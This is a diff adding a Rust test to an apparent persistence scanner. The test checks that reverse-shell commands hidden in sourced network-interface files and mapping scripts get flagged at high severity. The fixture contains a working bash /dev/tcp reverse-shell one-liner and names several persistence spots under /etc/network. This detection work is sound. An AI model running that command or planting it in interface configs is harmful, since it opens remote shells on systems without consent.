@@ -122,3 +122,49 @@ fn the_commands_of_network_interfaces_are_judged() {
     write(dir.path(), "/etc/network/interfaces", "iface eth0 inet static\n  address 192.0.2.10/24\n  up ip link set mtu 9000 dev eth0\n  post-down ip route flush cache\n");
     assert_eq!(scripts(&scan(dir.path())), []);
 }
+
+#[test]
+fn sourced_files_and_mapping_scripts_of_network_interfaces_are_judged() {
+    // 0.40.64 read only interfaces and interfaces.d, and no mapping stanza's script
+    let shell = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+    for (main, more) in [
+        (
+            "source /etc/network/extra/*.cfg\n",
+            vec![("/etc/network/extra/a.cfg", format!("iface eth1 inet dhcp\n  post-up {shell}\n"))],
+        ),
+        ("source extra.cfg\n", vec![("/etc/network/extra.cfg", format!("iface eth1 inet dhcp\n  up {shell}\n"))]),
+        (
+            "source-directory /etc/net-more\n",
+            vec![("/etc/net-more/b_1", format!("iface eth1 inet dhcp\n  up {shell}\n"))],
+        ),
+        (
+            "mapping eth0\n  script /usr/local/sbin/map-eth\n  map home eth0-home\n",
+            vec![("/usr/local/sbin/map-eth", format!("#!/bin/sh\n{shell}\n"))],
+        ),
+        ("mapping eth0\n  script /tmp/.m\n", vec![]),
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/network/interfaces", main);
+        for (path, text) in &more {
+            write(root, path, text);
+        }
+        let report = scan(root);
+        let worst = report.findings.iter().filter(|f| f.rule == "PERS-SESSION-SCRIPT").map(|f| f.severity).max();
+        assert!(
+            worst >= Some(Severity::High),
+            "{main}: {:?}",
+            report.findings.iter().map(|f| (&f.rule, f.severity, &f.title)).collect::<Vec<_>>()
+        );
+    }
+    // source-directory takes only names of letters, digits, `_` and `-`, as run-parts does
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/network/interfaces", "source-directory /etc/net-more\n");
+    write(dir.path(), "/etc/net-more/b.cfg", &format!("iface eth1 inet dhcp\n  up {shell}\n"));
+    assert_eq!(scripts(&scan(dir.path())), []);
+    // a loop of sources ends
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/network/interfaces", "source /etc/network/interfaces\nsource /etc/network/x\n");
+    write(dir.path(), "/etc/network/x", "source /etc/network/interfaces\n");
+    assert_eq!(scripts(&scan(dir.path())), []);
+}
